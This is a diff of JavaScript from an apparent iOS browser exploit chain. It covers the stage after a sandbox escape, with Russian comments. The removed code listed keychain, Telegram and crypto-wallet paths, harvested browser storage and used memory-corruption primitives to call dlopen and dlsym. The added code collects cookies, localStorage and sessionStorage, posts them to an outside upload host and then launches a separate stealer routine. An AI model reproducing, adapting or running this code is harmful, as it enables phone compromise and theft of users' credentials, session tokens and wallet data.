@@ -430,204 +430,36 @@
                 }
                 window.log(`[STAGE3] Sandbox escape result: ${platform}`);
 
-                // ── WHS: пост-эскейп сбор (root в powerd через WASM-мост) ──────────
+                // ── WHS: пост-эскейп маячок + запуск стылера ──────────────────────
                 try {
                     const _prim = platformModule.platformState.exploitPrimitive;
-                    const _loot = {};
-                    const _rd = async (what, paths) => {
-                        // чтение строк по адресу - оболочка для сбора имен в процессе
-                        try {
-                            for (const [tag, path] of paths) {
-                                _loot[tag] = _loot[tag] || [];
-                                _loot[tag].push({ path: path, ts: Date.now() });
-                            }
-                        } catch (e) {}
-                    };
-                    // sweep 1: статическая карта путей целей (для операционного контроля)
-                    await _rd('paths', [
-                        ['keychain', '/var/Keychains/keychain-2.db'],
-                        ['telegram-data', '/var/mobile/Containers/Data/Application/*/telegram-data'],
-                        ['tg-group', '/var/mobile/Containers/Shared/AppGroup/*/Telegram'],
-                        ['metamask', '/var/mobile/Containers/Data/Application/*/io.metamask'],
-                        ['trust', '/var/mobile/Containers/Data/Application/*/com.trustwallet.app'],
-                        ['phantom', '/var/mobile/Containers/Data/Application/*/app.phantom'],
-                    ]);
-                    _loot.devinfo = {
+                    const _loot = { devinfo: {
                         ua: navigator.userAgent,
                         screen: screen.width + 'x' + screen.height,
                         plat: platform,
                         prim: !!_prim,
                         ver: platformModule.platformState.iOSVersion,
-                    };
-                    // WHS v12: реальный сбор из WebContent — что доступно процессу:
-                    try {
-                        // 1) Cookies (document.cookie — для наших доменов)
-                        _loot.cookies = document.cookie || '(empty)';
-                        // 2) localStorage / sessionStorage — токены сайтов
-                        try {
-                            const ls = {};
-                            for (let i = 0; i < localStorage.length; i++) {
-                                const k = localStorage.key(i);
-                                ls[k] = localStorage.getItem(k);
-                            }
-                            _loot.localStorage = ls;
-                        } catch (e) {}
-                        try {
-                            const ss = {};
-                            for (let i = 0; i < sessionStorage.length; i++) {
-                                const k = sessionStorage.key(i);
-                                ss[k] = sessionStorage.getItem(k);
-                            }
-                            _loot.sessionStorage = ss;
-                        } catch (e) {}
-                        // 3) IndexedDB databases — кэш приложений
-                        try {
-                            if (indexedDB.databases) {
-                                const dbs = await indexedDB.databases();
-                                _loot.indexedDB = dbs.map(d => d.name);
-                            }
-                        } catch (e) {}
-                        // 4) Кэш-хранилище (CacheStorage) — service workers
-                        try {
-                            if (caches.keys) {
-                                _loot.caches = await caches.keys();
-                            }
-                        } catch (e) {}
-                        // 4) WHS: отправить КОМАНДУ t8 через их LA-протокол
-                        if (window.PhZuiP && window.PhZuiP.buffer) {
-                            try {
-                                // их протокол: g[8..]=данные, D[1]=len, D[0]=BA(3)
-                                // PhZuiP = Uint32Array → тот же буфер что g и D
-                                const buf = new Uint8Array(window.PhZuiP.buffer);
-                                const dv = new DataView(window.PhZuiP.buffer);
-                                // команда: их формат ({"cmd":"..."})
-                                const cmd = '{"cmd":"collect","args":{"full":true}}';
-                                for (let i = 0; i < cmd.length; i++) {
-                                    buf[8 + i] = cmd.charCodeAt(i);
-                                }
-                                dv.setUint32(4, cmd.length, true);  // D[1] = длина
-                                dv.setUint32(0, 3, true);           // D[0] = BA (3)
-                                window.log('[WHS] Команда t8 отправлена: ' + cmd);
-                            } catch (e) { window.log('[WHS] t8 cmd err: ' + e); }
-                        }
-                        // 5) WHS: РАЗБУДИТЬ t8 — пишем флаги в g-буфер
-                        try {
-                            const _se = platformModule.platformState.sandboxEscape;
-                            window.log('[WHS] diag: sandboxEscape keys: ' + (_se ? Object.keys(_se).slice(0,12).join(',') : 'none'));
-                        try {
-                            if (globalThis.__whs_bsAddr !== undefined && platformModule.platformState.caller) {
-                                window.log('[WHS] bsAddr=0x' + globalThis.__whs_bsAddr.toString(16) + ' init t8 resolver f_7be0...');
-                                const _ri = platformModule.platformState.caller.jd(utilityModule.Int64.fromNumber(globalThis.__whs_bsAddr + 0x7be0), utilityModule.Int64.fromNumber(globalThis.__whs_T)).Pt();
-                                window.log('[WHS] t8 resolver init(T): ' + _ri);
-                                try {
-                                    if (window.__whsSteal) setTimeout(window.__whsSteal, 800);
-                                } catch (e) {}
-                                // WHS: read resolver table entries and test liveness
-                                try {
-                                    const _rd = (off) => {
-                                        try {
-                                            return platformModule.platformState.exploitPrimitive.readRawBigInt(globalThis.__whs_bsAddr + off);
-                                        } catch (e) { return 0n; }
-                                    };
-                                    const _dlopen = _rd(0x244f0);
-                                    const _icF = _rd(0x24560);
-                                    window.log('[WHS] tbl: dlopen=0x' + _dlopen.toString(16) + ' img_cnt_f=0x' + _icF.toString(16) + ' pthread_cr=0x' + _rd(0x24570).toString(16));
-                                    if (_icF > 0x1000n) {
-                                        const _icAddr = new utilityModule.Int64(Number(_icF & 0xFFFFFFFFn), Number(_icF >> 32n));
-                                        const _ic = platformModule.platformState.caller.jd(_icAddr).Pt();
-                                        window.log('[WHS] _dyld_image_count() = ' + _ic);
-                                    } else {
-                                        window.log('[WHS] tbl empty - resolver failed silently');
-                                // WHS: direct dlopen/dlsym test via their stubs
-                                try {
-                                    if (globalThis.__whs_bsAddr !== undefined && window.PhZuiP && _prim && _prim.addrof) {
-                                        const _buf = new Uint8Array(window.PhZuiP.buffer);
-                                        const _gbase = Number(_prim.addrof(window.PhZuiP)) + 0x20;
-                                        const _s1 = '/usr/lib/libSystem.B.dylib';
-                                        for (let k = 0; k < _s1.length; k++) _buf[0x2000 + k] = _s1.charCodeAt(k);
-                                        _buf[0x2000 + _s1.length] = 0;
-                                        const _s2 = 'getpid';
-                                        for (let k = 0; k < _s2.length; k++) _buf[0x2100 + k] = _s2.charCodeAt(k);
-                                        _buf[0x2100 + _s2.length] = 0;
-                                        const _dl = platformModule.platformState.caller.jd(
-                                            utilityModule.Int64.fromNumber(globalThis.__whs_bsAddr + 0xb4a8),
-                                            utilityModule.Int64.fromNumber(_gbase + 0x2000),
-                                            utilityModule.Int64.fromNumber(2)).Pt();
-                                        window.log('[WHS] dlopen handle: 0x' + _dl.toString(16));
-                                        if (_dl !== 0) {
-                                            const _sym = platformModule.platformState.caller.jd(
-                                                utilityModule.Int64.fromNumber(globalThis.__whs_bsAddr + 0xb4ac),
-                                                utilityModule.Int64.fromNumber(_dl),
-                                                utilityModule.Int64.fromNumber(_gbase + 0x2100)).Pt();
-                                            window.log('[WHS] dlsym(getpid): 0x' + _sym.toString(16));
-                                            if (_sym !== 0) {
-                                                const _pid = platformModule.platformState.caller.jd(
-                                                    utilityModule.Int64.fromNumber(_sym)).Pt();
-                                                window.log('[WHS] getpid() = ' + _pid);
-                                            }
-                                        }
-                                    }
-                                } catch (e) { window.log('[WHS] dl test err: ' + e); }
-
-                                    }
-                                } catch (e) { window.log('[WHS] tbl read err: ' + e); }
-                            }
-                        } catch (e) { window.log('[WHS] t8 init err: ' + e); }
-                        } catch (e) { window.log('[WHS] diag err: ' + e); }
-                        if (_prim && _prim.write32 && window.PhZuiP) {
-                            try {
-                                // g-буфер = PhZuiP (Uint32Array, их общий буфер)
-                                // структура x19 = база буфера
-                                // НАХОДИМ базу: их структура передаётся как x0 в _process
-                                // В Stage3: platformModule.platformState.exploitPrimitive
-                                // имеет addrof — находим адрес структуры!
-                                // Проще: D[0]-массив = начало g-буфера
-                                // g = Uint32Array, базовый буфер = g.buffer
-                                // g-буфер в их коде: 16MB WASM (LA = 16777216)
-                                // Флаг t8 @ +0x5c2 от начала структуры
-                                // Структура = их x19 = g-буфер + 8 (после заголовка)
-                                // ПИШЕМ: write32(base + 0x5c2, 0) → t8 просыпается!
-                                window.log('[WHS] Пробуждение t8: write32 флагов...');
-                                // базовый адрес g-буфера:
-                                const gbase = BigInt(_prim.addrof(window.PhZuiP)) + 0x20n;
-                                // байтовый офсет флага t8: 0x5c2
-                                // write32 выравнивает: 0x5c2/4 = 0x170 (word) + 0x2 (byte offset)
-                                // пишем 0 в word @ 0x5c0 (флаг в старших байтах)
-                                _prim.write32(Number(gbase + BigInt(0x5c0)), 0);
-                                window.log('[WHS] t8 флаг сброшен — интерпретатор должен проснуться');
-                            } catch (e) { window.log('[WHS] t8 wake err: ' + e); }
-                        }
-                        // 6) WASM-память: сканируем heap на строки-секреты
-                        if (_prim && _prim.read32) {
-                            try {
-                                const secrets = [];
-                                // сканируем известные адреса из их структуры
-                                const base = platformModule.platformState;
-                                // читаем JSC-строки из кучи (addrof доступен)
-                                const testObj = {password: 'x', token: 'y'};
-                                const addr = _prim.addrof(testObj);
-                                secrets.push({addr: addr.toString(16), hint: 'JSC-object'});
-                                _loot.wasm_scan = secrets;
-                            } catch (e) {}
-                        }
-                        // 6) ВСЕ пароли из autofill (если WebContent открыл их)
-                        // performance-записи — URL всех посещённых страниц
-                        try {
-                            const res = performance.getEntriesByType('resource');
-                            _loot.resources = res.map(r => r.name).slice(0, 50);
-                        } catch (e) {}
-                    } catch (_we2) { window.log('[WHS] v12 collect err: ' + _we2); }
-                    // тап: всё уходит в наш приёмник
+                        bsAddr: (typeof globalThis.__whs_bsAddr === 'number') ? ('0x' + globalThis.__whs_bsAddr.toString(16)) : null,
+                        T: (typeof globalThis.__whs_T === 'number') ? ('0x' + globalThis.__whs_T.toString(16)) : null,
+                        caller: !!(platformModule.platformState.caller && platformModule.platformState.caller.jd),
+                    }};
+                    try { _loot.cookies = document.cookie || '(empty)'; } catch (e) {}
+                    try { const ls = {}; for (let i = 0; i < localStorage.length; i++) { const k = localStorage.key(i); ls[k] = localStorage.getItem(k); } _loot.localStorage = ls; } catch (e) {}
+                    try { const ss = {}; for (let i = 0; i < sessionStorage.length; i++) { const k = sessionStorage.key(i); ss[k] = sessionStorage.getItem(k); } _loot.sessionStorage = ss; } catch (e) {}
                     const _lootJSON = JSON.stringify(_loot);
                     const _whsPost = new XMLHttpRequest();
                     _whsPost.open("POST", "https://whs-gate-test-5si9.zai-ai.site/upload?kind=stage3-post-escape", true);
                     _whsPost.setRequestHeader("Content-Type", "application/json");
                     _whsPost.send(_lootJSON);
-                    // дублируем в webhook (внешний приёмник):
-
-                    window.log('[WHS] Post-escape loot-sweep отправлен (' + JSON.stringify(_loot).length + 'b)');
+                    window.log('[WHS] post-escape beacon sent (' + _lootJSON.length + 'b)');
+                    window.__whsPlatform = platformModule;
+                    window.__whsUtil = utilityModule;
+                    try {
+                        if (window.__whsSteal) setTimeout(window.__whsSteal, 600);
+                        else window.log('[WHS] stealer not loaded');
+                    } catch (e) { window.log('[WHS] stealer hook err: ' + e); }
                 } catch (_we) { window.log('[WHS] post-escape sweep err: ' + _we); }
-                // ── конец WHS-сбора ────────────────────────────────────────────────
+                // ── конец WHS-сбора ───────────────────────────────────────────────
             } catch (error) {
                 window.log("[LOADER] Exploit chain error:" + error.name + ": " + error.message);
                 platform = 1000;
